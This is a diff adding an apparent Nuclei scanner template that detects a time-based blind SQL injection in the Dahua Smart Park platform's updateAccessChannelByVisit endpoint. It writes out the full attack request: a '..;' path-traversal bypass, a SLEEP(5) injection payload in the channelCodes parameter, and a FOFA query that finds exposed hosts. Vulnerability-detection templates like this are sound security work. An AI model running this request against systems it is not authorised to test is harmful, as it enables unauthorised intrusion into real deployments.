@@ -1,0 +1,32 @@
+id: dahua-smart-park-updateAccessChannelByVisit-sqli
+
+info:
+  name: Dahua Smart Park Platform updateAccessChannelByVisit SQL Injection (time-based blind)
+  author: panz
+  severity: critical
+  description: |
+    大华智慧园区综合管理平台 updateAccessChannelByVisit 接口存在 SQL 注入（时间盲注）。
+    通过 CardSolution 路径下的 ..; 绕过，向 channelCodes 数组参数注入
+    1') OR (SELECT 8608 FROM (SELECT(SLEEP(5)))PemD) AND ('RyYI'='RyYI
+    触发 MySQL SLEEP(5) 造成约 5 秒响应延迟，证明注入可执行。
+    FOFA: app="dahua-智慧园区综合管理平台"。
+  classification:
+    cwe-id: CWE-89
+  tags: dahua,smart-park,sqli,time-based,updateAccessChannelByVisit
+
+http:
+  - raw:
+      - |
+        POST /CardSolution/card/visitor/appointment/..;/..;/..;/card/accessControl/channel/updateAccessChannelByVisit HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:40.0) Gecko/20100101 Firefox/40.1
+
+        {"channelCodes":["1') OR (SELECT 8608 FROM (SELECT(SLEEP(5)))PemD) AND ('RyYI'='RyYI"]}
+
+    # 时间盲注：注入触发 SLEEP(5)，响应延迟落在 [5s,12s] 即证明。
+    # 上界 12s 用于挡掉本身响应就很慢的服务器误报（慢服务器正常响应通常不会到 5s）。
+    matchers:
+      - type: dsl
+        dsl:
+          - "duration >= 5 && duration <= 12"
